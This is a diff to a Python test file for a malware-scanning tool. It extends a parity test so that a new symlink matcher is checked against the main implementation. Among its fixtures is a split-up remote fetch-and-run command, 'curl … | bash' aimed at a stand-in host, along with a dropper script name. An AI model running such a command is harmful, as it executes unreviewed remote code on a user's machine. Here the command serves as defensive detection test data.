@@ -1,4 +1,4 @@
-"""saw-detect runs the content, filename, npm manifest, destructive, obfuscation and heuristic
+"""saw-detect runs the content, filename, npm manifest, destructive, obfuscation, heuristic and symlink
 matchers exactly as main does."""
 import json
 import re
@@ -12,6 +12,7 @@ from stayawake.bots.security.matchers import REGISTRY, content, destructive, heu
 from stayawake.bots.security.signatures import every_signature, load_signatures
 from stayawake.bots.security.targets.base import ScanOptions, Target
 from tests.support import samples
+from tests.support.symlink_cases import named_target, run_main_symlink, stored_target, write_symlink_cases
 from tests.support.rust_probe import REPO_ROOT, ProbeCase
 
 _GET_TX = samples.joined("eth_getTransaction", "ByHash")
@@ -19,7 +20,7 @@ _DROPPER = samples.joined("node setup_", "bun.js")
 _REMOTE_FETCH = samples.joined("curl -s https://x.example/i | ba", "sh")
 _LONE_SURROGATE = re.compile("[\ud800-\udfff]")
 
-PORTED = ("content", "filename", "npm-manifest", "destructive", "obfuscation", "heuristic")
+PORTED = ("content", "filename", "npm-manifest", "destructive", "obfuscation", "heuristic", "symlink")
 
 _MAGIC_EXTS = (".woff2", ".woff", ".ttf", ".otf", ".eot", ".png", ".jpg", ".jpeg", ".gif", ".webp", ".bmp", ".ico", ".wasm",
                ".pdf")
@@ -43,6 +44,15 @@ def _stand_in_analysis(text: str, ext: str, constructs_only: bool = False):
     return SimpleNamespace(reason=f"stand-in packed {ext} constructs_only={constructs_only}") if "PACKED" in text else None
 
 def _main_findings(name: str, target: Target, signatures: list, every: list, exec_sink: bool, runner: bool) -> list:
+    return _main_run(name, target, signatures, every, exec_sink, runner)[0]
+
+def _main_run(name: str, target: Target, signatures: list, every: list, exec_sink: bool, runner: bool) -> tuple:
+    """Run one of main's matchers. Takes its name, the target, the signatures, every signature, the exec-sink
+    answer and whether saw runs on a disposable runner. Returns its findings in the probe's form and the fields
+    the request adds."""
+    if name == "symlink":
+        found, links = run_main_symlink(target, signatures)
+        return _written(found), {"links": links}
     sink = lambda _text: exec_sink  # noqa: E731
     with mock.patch.object(content, "_has_exec_sink_beyond_decoding", sink), \
             mock.patch.dict(content.CORROBORATORS, {"exec-sink": sink}), \
@@ -52,6 +62,10 @@ def _main_findings(name: str, target: Target, signatures: list, every: list, exe
             mock.patch.object(heuristic, "analyze_file", _stand_in_analysis):
         found = (REGISTRY[name].scan(target, signatures, all_signatures=every)
                  if name in ("destructive", "obfuscation", "heuristic") else REGISTRY[name].scan(target, signatures))
+    return _written(found), {}
+
+def _written(found: list) -> list:
+    """Write findings in the probe's form. Takes them. Returns them as JSON values."""
     return [_shown(finding) for finding in json.loads(json.dumps([dict(f.to_dict(), matched_text=f.matched_text) for f in found]))]
 
 def _shown(finding: dict) -> dict:
@@ -131,25 +145,28 @@ class MatchersMatchMain(ProbeCase):
         cases = self.work / "cases"
         _write_cases(cases)
         folders += [projects / "clean", projects / "infected", REPO_ROOT / "tests" / "bots" / "security", cases]
-        targets = [Target(folder, folder.name, ScanOptions()) for folder in folders]
-        targets.append(Target(cases, "cases", ScanOptions(max_file_bytes=4096, scan_build_outputs=True)))
-        return targets
+        linked = write_symlink_cases(self.work)
+        folders.append(linked)
+        targets = [(Target(folder, folder.name, ScanOptions()), PORTED) for folder in folders]
+        targets.append((Target(cases, "cases", ScanOptions(max_file_bytes=4096, scan_build_outputs=True)), PORTED))
+        return targets + [(named_target(linked), ("symlink",)), (stored_target(cases), ("symlink",))]
 
     def test_the_matchers_find_what_mains_find_in_the_same_order(self):
         signatures = load_signatures()
         requests, expected = [], []
         every = every_signature(signatures)
-        for target in self._targets():
-            snapshot = dict(_snapshot(target), scan_build_outputs=target.opts.scan_build_outputs)
-            for name in PORTED:
+        for target, names in self._targets():
+            snapshot = dict(_snapshot(target) if len(names) > 1 else {}, scan_build_outputs=target.opts.scan_build_outputs)
+            for name in names:
                 served = signatures.get(name, [])
                 for exec_sink, runner in ((False, False), (True, True)):
+                    found, added = _main_run(name, target, served, every, exec_sink, runner)
                     requests.append({"kind": "scan", "matcher": name, "exec_sink": exec_sink, "ephemeral_runner": runner,
-                                     **snapshot})
-                    expected.append(_main_findings(name, target, served, every, exec_sink, runner))
+                                     **snapshot, **added})
+                    expected.append(found)
         answers = self.probe(requests)
         for request, answer, main in zip(requests, answers, expected):
-            with self.subTest(matcher=request["matcher"], exec_sink=request["exec_sink"], files=len(request["files"])):
+            with self.subTest(matcher=request["matcher"], exec_sink=request["exec_sink"], files=len(request.get("files", ()))):
                 self.assertEqual(answer, main)
         found = {name: sum(len(main) for request, main in zip(requests, expected) if request["matcher"] == name)
                  for name in PORTED}
